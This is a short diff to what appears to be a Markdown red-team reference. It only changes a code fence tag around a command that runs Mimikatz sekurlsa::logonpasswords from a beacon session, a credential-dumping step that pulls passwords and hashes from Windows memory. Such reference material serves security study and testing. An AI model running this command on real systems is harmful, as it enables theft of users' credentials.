@@ -22,7 +22,7 @@
 
 ### Mimikatz — sekurlsa::logonpasswords
 
-```
+```text
 beacon> mimikatz !sekurlsa::logonpasswords
 ```
 
